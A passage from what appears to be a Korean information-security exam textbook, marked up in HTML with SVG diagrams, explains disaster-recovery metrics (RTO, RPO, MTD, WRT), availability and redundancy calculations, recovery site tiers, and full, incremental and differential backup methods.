+<text x="464" y="182" class="t-c t-b">RTO</text><text x="464" y="212" class="t-c t-s">이 사이 서비스가 멈춘다</text>
+<rect x="30" y="20" width="250" height="44" rx="6" class="bx-note"/><text x="155" y="40" class="t-c t-s">과거 쪽 = 데이터 손실</text><text x="155" y="56" class="t-c t-s">→ 백업 주기·복제 방식으로 줄인다</text>
+<rect x="440" y="20" width="260" height="44" rx="6" class="bx-note"/><text x="570" y="40" class="t-c t-s">미래 쪽 = 서비스 중단</text><text x="570" y="56" class="t-c t-s">→ 대기 설비·복구 사이트로 줄인다</text>
+<text x="360" y="250" class="t-c t-s">RPO = 0이면 데이터 손실 없음(동기식 복제), RTO = 0에 가까우면 무중단(미러 사이트)</text>
+</svg>
+<figcaption><b>그림 28-7</b> 재해 시점을 기준으로 RPO는 과거 쪽(데이터), RTO는 미래 쪽(시간)을 잰다. 이 그림 하나로 두 지표를 구분할 수 있다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" aria-labelledby="f8t" xmlns="http://www.w3.org/2000/svg"><title id="f8t">MTD는 RTO와 WRT의 합보다 크거나 같다</title><defs><marker id="a28-8" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M60 70 V200" class="ln-thin"/><text x="60" y="58" class="t-c t-bad">재해</text>
+<rect x="60" y="80" width="375" height="40" rx="4" class="bx-proc"/><text x="247" y="105" class="t-c">RTO 5시간: 시스템 복구</text>
+<rect x="435" y="80" width="150" height="40" rx="4" class="bx-key"/><text x="510" y="105" class="t-c">WRT 2시간</text>
+<rect x="60" y="140" width="600" height="40" rx="4" class="bx-cipher"/><text x="360" y="165" class="t-c t-b">MTD 8시간</text>
+<rect x="585" y="80" width="75" height="40" rx="4" class="bx-note"/><text x="622" y="105" class="t-c t-s">여유 1h</text>
+<text x="360" y="212" class="t-c t-s">RTO + WRT ≤ MTD 이어야 한다. 5 + 2 = 7 ≤ 8 이므로 이 목표는 성립한다.</text>
+</svg>
+<figcaption><b>그림 28-8</b> MTD 안에 RTO와 WRT가 모두 들어가야 한다. RTO만 MTD에 맞추고 WRT를 잊으면 업무 정상화는 한계를 넘긴다.</figcaption>
+</figure>
+
+<p class="eq">RTO + WRT ≤ MTD</p>
+
+<p>교재에 따라 <strong>MTD = RTO + WRT</strong>로 쓴다. MTD를 꽉 채워 RTO와 WRT를 잡은 경우의 식이다. 계획은 MTD를 넘지만 않으면 되므로 부등식이 더 일반적인 표현이고, 시험에서는 둘 다 같은 관계로 본다.</p>
+
+<h3>계산 예: 백업 주기와 RPO</h3>
+
+<p>DB를 6시간마다(00:00, 06:00, 12:00, 18:00) 백업하는 시스템에서 14:30에 저장장치가 망가졌다. 복구를 시작해 20:30에 서비스가 다시 열렸다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 240" role="img" aria-labelledby="f9t" xmlns="http://www.w3.org/2000/svg"><title id="f9t">6시간 백업 주기에서의 실제 데이터 손실과 중단 시간</title><defs><marker id="a28-9" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M40 100 H700" class="ln" marker-end="url(#a28-9)"/>
+<path d="M60 92 V108 M200 92 V108 M340 92 V108 M480 92 V108 M620 92 V108" class="ln"/>
+<text x="60" y="126" class="t-c t-s">00:00</text><text x="200" y="126" class="t-c t-s">06:00</text><text x="340" y="126" class="t-c t-s">12:00</text><text x="480" y="126" class="t-c t-s">18:00</text><text x="620" y="126" class="t-c t-s">24:00</text>
+<rect x="52" y="64" width="16" height="22" rx="3" class="bx-key"/><rect x="192" y="64" width="16" height="22" rx="3" class="bx-key"/><rect x="332" y="64" width="16" height="22" rx="3" class="bx-key"/><rect x="472" y="64" width="16" height="22" rx="3" class="bx-key"/>
+<text x="60" y="56" class="t-c t-s">백업</text><text x="200" y="56" class="t-c t-s">백업</text><text x="340" y="56" class="t-c t-s">백업</text><text x="480" y="56" class="t-c t-s">(못 함)</text>
+<path d="M398 80 V120" class="ln-bad"/><text x="398" y="74" class="t-c t-bad">14:30 장애</text>
+<rect x="340" y="140" width="58" height="26" rx="3" class="bx-cipher"/><text x="369" y="158" class="t-c t-s">2.5h</text>
+<text x="300" y="158" class="t-e t-s">잃은 데이터</text>
+<rect x="398" y="140" width="140" height="26" rx="3" class="bx-note"/><text x="468" y="158" class="t-c t-s">중단 6h</text>
+<path d="M538 136 V170" class="ln"/><text x="545" y="158" class="t-s">20:30 재개</text>
+<text x="360" y="200" class="t-c t-s">최악의 경우: 장애가 17:59에 나면 12:00 이후 약 6시간 치를 잃는다 → 이 백업 주기로 보장할 수 있는 RPO는 6시간</text>
+<text x="360" y="224" class="t-c t-s">요구 RPO가 4시간이면 주기를 4시간 이하로 줄이거나 로그(저널) 전송을 더해야 한다</text>
+</svg>
+<figcaption><b>그림 28-9</b> 6시간 주기 백업의 예. 이번 사고의 실제 손실은 2.5시간 치지만, 계획이 보장하는 RPO는 최악의 경우인 백업 주기(6시간)로 따진다.</figcaption>
+</figure>
+
+<ul>
+<li>이번 사고에서 잃은 데이터: 12:00 백업 이후 14:30까지 <strong>2시간 30분</strong> 치.</li>
+<li>이번 사고의 중단 시간: 14:30부터 20:30까지 <strong>6시간</strong>. 요구 RTO가 4시간이었다면 목표를 못 맞춘 것이다.</li>
+<li>설계상 보장되는 RPO: 백업 직전에 장애가 나는 최악의 경우를 따져 <strong>백업 주기 6시간</strong>. 백업 작업 자체에 걸리는 시간과 백업 매체를 소산지로 옮기는 주기까지 넣으면 더 길어질 수 있다.</li>
+</ul>
+
+<h3>가용성과 이중화</h3>
+
+<p><strong>가용성</strong>(Availability)은 인가된 사용자가 필요할 때 시스템을 쓸 수 있는 정도이며, 운영 기간 중 정상 작동한 시간의 비율로 잰다. 고장 사이의 평균 정상 작동 시간인 <strong>평균 고장 간격</strong>(MTBF, Mean Time Between Failures)과 고장 한 번을 고치는 데 드는 <strong>평균 수리 시간</strong>(MTTR, Mean Time To Repair)으로 쓰면 다음과 같다.</p>
+
+<p class="eq">가용성 = MTBF ÷ (MTBF + MTTR)</p>
+
+<p>예: MTBF가 990시간, MTTR이 10시간이면 가용성은 990 ÷ 1,000 = 99.0%다. 같은 장비라도 MTTR을 1시간으로 줄이면(예비 부품 상주, 자동 전환) 990 ÷ 991 ≈ 99.9%가 된다. 가용성을 높이는 길은 고장을 줄이는 것(MTBF↑)과 빨리 고치는 것(MTTR↓) 두 가지다. RTO는 MTTR을 계획 차원에서 정한 상한이라고 볼 수 있다.</p>
+
+<table>
+<thead><tr><th>가용성</th><th>흔한 이름</th><th>1년(8,760시간) 중 허용 중단</th></tr></thead>
+<tbody>
+<tr><td>99%</td><td>투 나인</td><td>약 87.6시간(약 3.65일)</td></tr>
+<tr><td>99.9%</td><td>쓰리 나인</td><td>약 8.76시간</td></tr>
+<tr><td>99.99%</td><td>포 나인</td><td>약 52.6분</td></tr>
+<tr><td>99.999%</td><td>파이브 나인</td><td>약 5.26분</td></tr>
+</tbody>
+</table>
+
+<figure class="fig">
+<svg viewBox="0 0 720 240" role="img" aria-labelledby="f10t" xmlns="http://www.w3.org/2000/svg"><title id="f10t">직렬 구성과 병렬 구성의 가용성</title><defs><marker id="a28-10" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="180" y="24" class="t-c t-b">직렬: 하나라도 죽으면 전체 중단</text>
+<rect x="40" y="50" width="100" height="44" rx="6" class="bx-plain"/><text x="90" y="77" class="t-c">웹 99%</text>
+<rect x="210" y="50" width="100" height="44" rx="6" class="bx-plain"/><text x="260" y="77" class="t-c">DB 99%</text>
+<path d="M140 72 H208" class="ln" marker-end="url(#a28-10)"/>
+<text x="180" y="130" class="t-c">0.99 × 0.99 = 0.9801</text>
+<text x="180" y="154" class="t-c t-bad">98.01% (부품보다 낮아진다)</text>
+<text x="540" y="24" class="t-c t-b">병렬: 둘 다 죽어야 전체 중단</text>
+<rect x="420" y="42" width="100" height="40" rx="6" class="bx-proc"/><text x="470" y="67" class="t-c">서버A 99%</text>
+<rect x="420" y="92" width="100" height="40" rx="6" class="bx-proc"/><text x="470" y="117" class="t-c">서버B 99%</text>
+<path d="M380 87 H400 V62 H418 M400 87 V112 H418" class="ln"/><path d="M520 62 H540 V87 H560 M540 112 V87" class="ln"/>
+<text x="600" y="92" class="t-s">출력</text>
+<text x="540" y="160" class="t-c">1 − (0.01 × 0.01) = 0.9999</text>
+<text x="540" y="184" class="t-c t-b">99.99% (이중화의 효과)</text>
+<text x="360" y="224" class="t-c t-s">고장이 서로 독립이라는 가정. 같은 전원·같은 건물을 쓰면 함께 죽으므로(공통 원인 고장) 실제 효과는 이보다 작다.</text>
+</svg>
+<figcaption><b>그림 28-10</b> 직렬로 이어진 구성요소는 가용성을 곱해서 깎고, 병렬(이중화)은 "모두 고장 날 확률"만 남긴다. 단일 장애점(SPOF, Single Point of Failure)을 없애는 것이 이중화의 목적이다.</figcaption>
+</figure>
+
+<div class="deep"><strong>심화 — 지표들 사이의 관계와 SDO</strong>
+<p>교재에 따라 지표가 더 나온다. 서비스 제공 목표(SDO, Service Delivery Objective)는 대체 운영 기간 동안 제공해야 하는 서비스 수준(예: 평소 처리량의 50%)이다. 핫 사이트(Hot Site)가 주 사이트의 절반 용량이라면 SDO가 50%인 셈이다. 최대 허용 중단(MTD)과 RTO의 관계는 "목표 ≤ 한계"이고, RPO는 시간 단위로 쓰지만 사실은 데이터량의 상한이라는 점에 주의한다. 같은 RPO 1시간이라도 평소에는 거래 몇 건, 대목에는 수만 건이 된다. 그래서 금융 거래처럼 건당 가치가 큰 데이터는 RPO를 0에 가깝게(동기식 복제[Synchronous Replication]) 두고, RTO는 상대적으로 덜 엄격하게 두는 조합이 흔하다. RTO와 RPO는 서로 독립이어서 "RTO는 짧은데 RPO는 긴"(빨리 뜨지만 하루 치 데이터를 잃는) 설계도 가능하다.</p>
+</div>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li><strong>RTO = 시간(얼마나 빨리), RPO = 시점(얼마만큼의 데이터).</strong> "RPO는 재해 후 시스템을 복구하는 데 걸리는 목표 시간"은 틀린 설명이다.</li>
+<li>RPO를 줄이는 수단은 백업 주기 단축·실시간 복제이고, RTO를 줄이는 수단은 대기 설비(핫·미러 사이트[Mirror Site])·자동 전환이다. 서로 바꿔 묻는다.</li>
+<li>RTO와 RPO는 <strong>작을수록</strong> 엄격하고 비싸다. 0에 가까울수록 미러 사이트·동기식 복제가 필요하다.</li>
+<li>RTO는 MTD를 넘을 수 없다. "RTO를 MTD보다 길게 잡는다"는 틀리다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 5 -->
+<h2 id="s5">5. 복구 사이트</h2>
+
+<div class="motive"><strong>왜 여러 등급이 있나</strong>
+전산실이 통째로 못 쓰게 되면 다른 곳에서 시스템을 돌려야 한다. 가장 확실한 방법은 똑같은 센터를 하나 더 지어 늘 함께 돌리는 것이지만, 비용이 두 배가 된다. 반대로 빈 건물만 빌려 두면 싸지만 장비를 들여와 설치하는 데 몇 주가 걸린다. BIA가 정한 RTO·RPO에 맞춰 "얼마나 준비해 둘 것인가"를 고르게 한 것이 미러·핫·웜·콜드라는 등급이다. 준비를 많이 해 둘수록 빨리 복구되고 비싸다.
+</div>
+
+<p><strong>복구 사이트</strong>(Recovery Site)는 주 전산 센터가 쓸 수 없게 되었을 때 업무와 시스템을 대신 운영하는 대체 시설이다. 무엇을 미리 갖춰 두었는가에 따라 나뉜다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 320" role="img" aria-labelledby="f11t" xmlns="http://www.w3.org/2000/svg"><title id="f11t">복구 사이트별로 미리 갖춘 요소</title><defs></defs>
+<text x="100" y="24" class="t-c t-b">갖춘 요소</text>
+<text x="250" y="24" class="t-c t-b">미러 사이트</text><text x="400" y="24" class="t-c t-b">핫 사이트</text><text x="550" y="24" class="t-c t-b">웜 사이트</text><text x="670" y="24" class="t-c t-b">콜드</text>
+<rect x="20" y="40" width="160" height="40" rx="4" class="bx"/><text x="100" y="65" class="t-c">공간·전원·공조</text>
+<rect x="20" y="90" width="160" height="40" rx="4" class="bx"/><text x="100" y="115" class="t-c">통신 회선</text>
+<rect x="20" y="140" width="160" height="40" rx="4" class="bx"/><text x="100" y="165" class="t-c">주요 장비(일부)</text>
+<rect x="20" y="190" width="160" height="40" rx="4" class="bx"/><text x="100" y="215" class="t-c">전체 장비·SW</text>
+<rect x="20" y="240" width="160" height="40" rx="4" class="bx"/><text x="100" y="265" class="t-c">최신 데이터</text>
+<rect x="190" y="40" width="120" height="240" rx="4" class="bx-proc"/>
+<text x="250" y="65" class="t-c">●</text><text x="250" y="115" class="t-c">●</text><text x="250" y="165" class="t-c">●</text><text x="250" y="215" class="t-c">● 가동 중</text><text x="250" y="265" class="t-c">● 실시간</text>
+<rect x="340" y="40" width="120" height="240" rx="4" class="bx-proc"/>
+<text x="400" y="65" class="t-c">●</text><text x="400" y="115" class="t-c">●</text><text x="400" y="165" class="t-c">●</text><text x="400" y="215" class="t-c">● 대기</text><text x="400" y="265" class="t-c">● 동기화</text>
+<rect x="490" y="40" width="120" height="240" rx="4" class="bx-key"/>
+<text x="550" y="65" class="t-c">●</text><text x="550" y="115" class="t-c">●</text><text x="550" y="165" class="t-c">●</text><text x="550" y="215" class="t-c">○ 반입 필요</text><text x="550" y="265" class="t-c">○ 백업 반입</text>
+<rect x="630" y="40" width="80" height="240" rx="4" class="bx-cipher"/>
+<text x="670" y="65" class="t-c">●</text><text x="670" y="115" class="t-c">△</text><text x="670" y="165" class="t-c">○</text><text x="670" y="215" class="t-c">○</text><text x="670" y="265" class="t-c">○</text>
+<text x="360" y="306" class="t-c t-s">● 갖춤  △ 일부·배선만  ○ 재해 뒤에 들여옴. 오른쪽으로 갈수록 싸고 느리다.</text>
+</svg>
+<figcaption><b>그림 28-11</b> 복구 사이트 네 등급이 미리 갖춘 것. 차이는 결국 "재해 뒤에 무엇을 새로 들여와야 하는가"다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>미러 사이트<br>(Mirror Site)</th><th>핫 사이트<br>(Hot Site)</th><th>웜 사이트<br>(Warm Site)</th><th>콜드 사이트<br>(Cold Site)</th></tr></thead>
+<tbody>
+<tr><th>정의</th><td>주 센터와 같은 시스템을 갖추고 <strong>동시에 가동</strong>하는 센터</td><td>같은 수준의 장비를 <strong>대기 상태</strong>로 두고 데이터를 동기화하는 센터</td><td>중요 장비·회선 일부만 갖추고 데이터는 백업으로 반입하는 센터</td><td>공간·전원·배선 같은 <strong>기반 시설만</strong> 갖춘 센터</td></tr>
+<tr><th>데이터</th><td>실시간 동기화(액티브-액티브)</td><td>실시간 또는 주기적 복제(액티브-스탠바이)</td><td>주기적 백업 매체 반입</td><td>재해 뒤 백업 매체 반입</td></tr>
+<tr><th>복구 시간(대략)</th><td>즉시(수 분 이내)</td><td>수 시간 이내</td><td>수일 ~ 수주</td><td>수주 ~ 수개월</td></tr>
+<tr><th>비용</th><td>가장 높음</td><td>높음</td><td>중간</td><td>가장 낮음</td></tr>
+<tr><th>장점</th><td>RTO·RPO가 0에 가까움, 부하 분산 겸용</td><td>빠른 전환, 미러보다 저렴</td><td>비용과 속도의 절충</td><td>싸고 준비가 쉬움</td></tr>
+<tr><th>단점</th><td>구축·운영비, 원격지 동기화 지연</td><td>유지비, 정기 점검 필요</td><td>복구 시간이 길고 장비 호환 확인 필요</td><td>장비 조달·설치가 오래 걸려 사실상 장기 재해용</td></tr>
+<tr><th>맞는 업무</th><td>금융 거래, 결제처럼 중단 불가</td><td>핵심 온라인 서비스</td><td>중요하지만 하루 이상 버틸 수 있는 업무</td><td>MTD가 긴 업무</td></tr>
+</tbody>
+</table>
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 280" role="img" aria-labelledby="f12t" xmlns="http://www.w3.org/2000/svg"><title id="f12t">복구 시간과 비용의 절충</title><defs><marker id="a28-12" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M80 240 H690" class="ln" marker-end="url(#a28-12)"/><path d="M80 240 V30" class="ln" marker-end="url(#a28-12)"/>
+<text x="690" y="262" class="t-e t-s">복구 시간(RTO) →</text><text x="90" y="34" class="t-s">비용</text>
+<path d="M110 50 C 180 120, 260 190, 640 220" class="ln-dash"/><path d="M110 232 C 320 222, 520 160, 660 60" class="ln-bad-dash"/>
+<rect x="100" y="44" width="90" height="28" rx="4" class="bx-proc"/><text x="145" y="63" class="t-c t-s">미러</text>
+<rect x="200" y="122" width="90" height="28" rx="4" class="bx-proc"/><text x="245" y="141" class="t-c t-s">핫</text>
+<rect x="360" y="172" width="90" height="28" rx="4" class="bx-key"/><text x="405" y="191" class="t-c t-s">웜</text>
+<rect x="580" y="192" width="90" height="28" rx="4" class="bx-cipher"/><text x="625" y="211" class="t-c t-s">콜드</text>
+<text x="652" y="54" class="t-e t-sb">중단 손실(중단이 길수록 증가)</text><text x="250" y="110" class="t-sk">복구 수단 비용</text>
+<text x="400" y="80" class="t-c t-s">복구 시간을 줄일수록 비용은 급격히 오른다</text>
+</svg>
+<figcaption><b>그림 28-12</b> 복구 수단의 비용과 복구 시간은 반비례 관계다(개념도). BIA의 중단 손실과 복구 비용의 합이 가장 작아지는 지점에서 등급을 고른다.</figcaption>
+</figure>
+
+<h3>그 밖의 대체 방식</h3>
+
+<table>
+<thead><tr><th>방식</th><th>뜻</th><th>주의점</th></tr></thead>
+<tbody>
+<tr><th>상호 지원 협정<br>(Reciprocal Agreement)</th><td>비슷한 시스템을 쓰는 두 조직이 재해 때 서로의 설비를 빌려 주기로 약속</td><td>돈이 거의 안 들지만, 상대 설비에 여유가 없거나 장비가 바뀌어 호환이 깨지기 쉽고, 지역 재해면 둘이 함께 당한다. 내 데이터를 남의 센터에 올리는 보안 문제도 있다. 강제력이 약하다.</td></tr>
+<tr><th>이동식 사이트<br>(Mobile Site)</th><td>트레일러·컨테이너에 설비를 싣고 현장으로 옮기는 방식</td><td>빨리 배치할 수 있지만 용량이 작다.</td></tr>
+<tr><th>다중 사이트<br>(Multiple Sites)</th><td>업무를 여러 센터에 나눠 평소에도 분산 운영</td><td>한 곳을 잃어도 나머지가 처리. 미러 사이트와 비슷한 효과와 비용.</td></tr>
+<tr><th>서비스 위탁·클라우드 재해 복구</th><td>전문 업체나 클라우드에 대체 설비를 맡김</td><td>계약서에 RTO·RPO·보안 요구사항을 명시하고, 동시에 여러 고객이 재해를 겪을 때의 우선순위를 확인한다.</td></tr>
+</tbody>
+</table>
+
+<p>국내 재해 복구 지침 계열의 교재는 재해 복구 센터를 <strong>누가 짓고(구축 형태) 누가 돌리는가(운영 형태)</strong>로도 나눈다. 위 표와 다른 축의 분류이므로 함께 기억한다.</p>
+
+<table>
+<thead><tr><th>구분</th><th>형태</th><th>뜻</th></tr></thead>
+<tbody>
+<tr><th rowspan="3">구축 형태</th><td>독자 구축</td><td>한 기관이 단독으로 재해 복구 센터를 짓는다. 통제가 쉽지만 비용이 가장 크다.</td></tr>
+<tr><td>공동 구축</td><td>여러 기관이 한 센터를 함께 짓고 나눠 쓴다. 비용을 나누지만 동시에 재해를 겪으면 자원을 다툰다.</td></tr>
+<tr><td>상호 구축</td><td>두 기관이 서로의 전산 센터를 상대의 재해 복구 센터로 쓴다. 위 상호 지원 협정과 같은 발상이다.</td></tr>
+<tr><th rowspan="3">운영 형태</th><td>자체 운영</td><td>기관의 인력이 직접 운영한다.</td></tr>
+<tr><td>공동 운영</td><td>센터를 함께 구축한 기관들이 함께 운영한다.</td></tr>
+<tr><td>위탁 운영</td><td>전문 업체에 운영을 맡긴다. 위 서비스 위탁과 대응한다.</td></tr>
+</tbody>
+</table>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="f13t" xmlns="http://www.w3.org/2000/svg"><title id="f13t">대체 사이트로 옮길 때와 원 사이트로 돌아올 때의 순서</title><defs><marker id="a28-13" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="90" width="150" height="70" rx="8" class="bx-cipher"/><text x="85" y="120" class="t-c t-b">주 사이트</text><text x="85" y="142" class="t-c t-s">피해 → 복구 공사</text>
+<rect x="560" y="90" width="150" height="70" rx="8" class="bx-proc"/><text x="635" y="120" class="t-c t-b">대체 사이트</text><text x="635" y="142" class="t-c t-s">임시 운영</text>
+<path d="M160 100 C 300 80, 420 80, 558 100" class="ln" marker-end="url(#a28-13)"/>
+<text x="360" y="32" class="t-c t-b">이전: 가장 중요한 업무부터</text>
+<text x="360" y="54" class="t-c t-s">결제 → 주문 조회 → 급여 → 게시판</text>
+<path d="M558 152 C 420 175, 300 175, 162 152" class="ln" marker-end="url(#a28-13)"/>
+<text x="360" y="200" class="t-c t-b">복귀: 덜 중요한 업무부터</text>
+<text x="360" y="222" class="t-c t-s">게시판 → 급여 → 주문 조회 → 결제</text>
+<text x="360" y="125" class="t-c t-s">복구된 주 사이트를 덜 중요한 업무로 먼저 시험해 본다</text>
+</svg>
+<figcaption><b>그림 28-13</b> 대체 사이트로 갈 때는 핵심 업무를 먼저 옮기고, 원 사이트로 돌아올 때는 덜 중요한 업무부터 옮겨 주 사이트가 정말 정상인지 확인한다. 핵심 업무는 맨 마지막에 돌아온다.</figcaption>
+</figure>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>미러 사이트와 핫 사이트의 차이는 <strong>동시 가동(액티브-액티브) 대 대기(액티브-스탠바이)</strong>다. "핫 사이트는 주 센터와 동시에 같은 업무를 처리한다"는 미러 사이트의 설명이다.</li>
+<li>웜 사이트는 장비 일부만 있어 데이터와 나머지 장비를 들여와야 한다. 콜드 사이트에는 컴퓨터 장비가 <strong>없다</strong>.</li>
+<li>복구 시간의 숫자(핫 = 4시간 이내, 24시간 이내 등)는 교재마다 다르다. 시험은 대부분 <strong>순서</strong>(미러 &lt; 핫 &lt; 웜 &lt; 콜드)와 각 등급이 갖춘 것을 묻는다.</li>
+<li>복구 사이트는 주 사이트와 <strong>같은 재해를 함께 당하지 않을 만큼</strong> 떨어져 있어야 한다. 그러나 너무 멀면 동기식 복제가 어렵고 인력 이동이 힘들다.</li>
+<li>상호 지원 협정은 가장 싸지만 <strong>보안·호환성·강제력</strong>이 약점이다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 6 -->
+<h2 id="s6">6. 백업과 이중화</h2>
+
+<div class="motive"><strong>왜 여러 백업 방식이 생겼나</strong>
+날마다 디스크 전체를 복사하면(전체 백업[Full Backup]) 복원은 쉽지만 시간과 저장 공간이 너무 든다. 그래서 "바뀐 것만" 복사하는 방법이 나왔는데, 무엇을 기준으로 "바뀐 것"을 셀지에 따라 증분과 차등이 갈린다. 증분은 백업이 빠른 대신 복원할 때 여러 개를 이어 붙여야 하고, 차등은 그 반대다. 한편 백업은 아무리 자주 해도 "마지막 백업 이후"를 잃는다. 데이터 손실을 0에 가깝게 하려면 쓰는 즉시 다른 곳에도 쓰는 복제와 RAID(Redundant Array of Independent Disks) 같은 이중화가 필요했다. 그리고 이중화는 실수나 랜섬웨어 암호화까지 그대로 복제하므로, 백업을 대신하지 못한다.
+</div>
+
+<h3>전체·증분·차등 백업</h3>
+
+<ul>
+<li><strong>전체 백업</strong>(Full Backup): 대상 데이터를 모두 복사한다.</li>
+<li><strong>증분 백업</strong>(Incremental Backup): <strong>직전 백업(종류 무관)</strong> 이후 바뀐 데이터만 복사한다.</li>
+<li><strong>차등 백업</strong>(Differential Backup): <strong>마지막 전체 백업</strong> 이후 바뀐 데이터를 모두 복사한다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 330" role="img" aria-labelledby="f14t" xmlns="http://www.w3.org/2000/svg"><title id="f14t">증분 백업과 차등 백업의 주간 예와 목요일 장애 시 복원 세트</title><defs></defs>
+<text x="140" y="24" class="t-c t-s">일(전체)</text><text x="260" y="24" class="t-c t-s">월</text><text x="380" y="24" class="t-c t-s">화</text><text x="500" y="24" class="t-c t-s">수</text><text x="620" y="24" class="t-c t-bad">목 아침 장애</text>
+<text x="10" y="70" class="t-b">증분</text>
+<rect x="90" y="40" width="100" height="50" rx="4" class="bx-key"/><text x="140" y="70" class="t-c">전체 100GB</text>
+<rect x="225" y="52" width="70" height="26" rx="4" class="bx-plain"/><text x="260" y="70" class="t-c t-s">월분 10</text>
+<rect x="345" y="52" width="70" height="26" rx="4" class="bx-plain"/><text x="380" y="70" class="t-c t-s">화분 10</text>
+<rect x="465" y="52" width="70" height="26" rx="4" class="bx-plain"/><text x="500" y="70" class="t-c t-s">수분 10</text>
+<path d="M620 36 V300" class="ln-bad"/>
+<rect x="90" y="100" width="520" height="30" rx="4" class="bx-proc"/><text x="350" y="120" class="t-c t-s">복원 세트: 전체 + 월 + 화 + 수 (4개, 순서대로) · 백업 저장 합 30GB</text>
+<text x="10" y="190" class="t-b">차등</text>
+<rect x="90" y="160" width="100" height="50" rx="4" class="bx-key"/><text x="140" y="190" class="t-c">전체 100GB</text>
+<rect x="225" y="172" width="70" height="26" rx="4" class="bx-plain"/><text x="260" y="190" class="t-c t-s">월분 10</text>
+<rect x="335" y="166" width="90" height="38" rx="4" class="bx-plain"/><text x="380" y="183" class="t-c t-s">월+화</text><text x="380" y="198" class="t-c t-s">20</text>
+<rect x="445" y="160" width="110" height="50" rx="4" class="bx-plain"/><text x="500" y="182" class="t-c t-s">월+화+수</text><text x="500" y="200" class="t-c t-s">30</text>
+<rect x="90" y="220" width="520" height="30" rx="4" class="bx-proc"/><text x="350" y="240" class="t-c t-s">복원 세트: 전체 + 수요일 차등 (2개) · 백업 저장 합 60GB</text>
+<text x="360" y="284" class="t-c t-s">가정: 날마다 서로 다른 파일 10GB가 바뀐다. 같은 파일이 거듭 바뀌면 차등 크기는 덜 늘어난다.</text>
+<text x="360" y="306" class="t-c t-s">증분 = 백업 빠름·복원 느림, 차등 = 백업 점점 느려짐·복원 빠름</text>
+</svg>
+<figcaption><b>그림 28-14</b> 일요일 전체 백업, 평일 매일 밤 부분 백업, 목요일 아침 장애. 증분은 전체 백업 뒤의 증분을 <strong>모두</strong> 순서대로, 차등은 <strong>마지막 차등 하나만</strong> 전체 백업 위에 덮는다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>전체</th><th>증분</th><th>차등</th></tr></thead>
+<tbody>
+<tr><th>복사 기준</th><td>전부</td><td>직전 백업 이후 변경분</td><td>마지막 전체 백업 이후 변경분</td></tr>
+<tr><th>백업 시간·용량</th><td>가장 큼</td><td>가장 작음(매일 비슷)</td><td>날이 갈수록 커짐</td></tr>
+<tr><th>복원에 필요한 세트</th><td>1개</td><td>전체 + 그 뒤 증분 전부</td><td>전체 + 마지막 차등 1개</td></tr>
+<tr><th>복원 속도</th><td>가장 빠름</td><td>가장 느림(세트 하나만 깨져도 그 뒤 복원 불가)</td><td>중간</td></tr>
+<tr><th>아카이브 비트</th><td>지움</td><td>지움</td><td>지우지 않음</td></tr>
+</tbody>
+</table>
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 220" role="img" aria-labelledby="f15t" xmlns="http://www.w3.org/2000/svg"><title id="f15t">아카이브 비트로 변경 파일을 고르는 방식</title><defs><marker id="a28-15" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="40" width="150" height="60" rx="6" class="bx-plain"/><text x="85" y="66" class="t-c">파일 수정</text><text x="85" y="86" class="t-c t-s">OS가 비트를 1로</text>
+<rect x="200" y="40" width="120" height="60" rx="6" class="bx-key"/><text x="260" y="66" class="t-c t-b">A = 1</text><text x="260" y="86" class="t-c t-s">"백업 필요"</text>
+<path d="M160 70 H198" class="ln" marker-end="url(#a28-15)"/>
+<rect x="380" y="10" width="160" height="56" rx="6" class="bx-proc"/><text x="460" y="34" class="t-c">전체·증분 백업</text><text x="460" y="54" class="t-c t-s">복사 후 A = 0</text>
+<rect x="380" y="80" width="160" height="56" rx="6" class="bx-proc"/><text x="460" y="104" class="t-c">차등 백업</text><text x="460" y="124" class="t-c t-s">복사 후 A = 1 유지</text>
+<path d="M320 62 L378 40" class="ln" marker-end="url(#a28-15)"/><path d="M320 78 L378 106" class="ln" marker-end="url(#a28-15)"/>
+<rect x="580" y="10" width="130" height="56" rx="6" class="bx"/><text x="645" y="34" class="t-c t-s">다음 증분은</text><text x="645" y="54" class="t-c t-s">그 뒤 변경분만</text>
+<rect x="580" y="80" width="130" height="56" rx="6" class="bx"/><text x="645" y="104" class="t-c t-s">다음 차등도</text><text x="645" y="124" class="t-c t-s">또 복사(누적)</text>
+<path d="M540 38 H578" class="ln" marker-end="url(#a28-15)"/><path d="M540 108 H578" class="ln" marker-end="url(#a28-15)"/>
+<text x="360" y="176" class="t-c t-s">윈도우 파일 시스템의 아카이브(Archive) 속성. 차등이 비트를 지우지 않으니 전체 백업 이후 변경분이 계속 쌓인다.</text>
+<text x="360" y="200" class="t-c t-s">현대 백업 소프트웨어는 비트 대신 변경 저널·스냅샷 비교를 쓰기도 하지만 원리는 같다.</text>
+</svg>
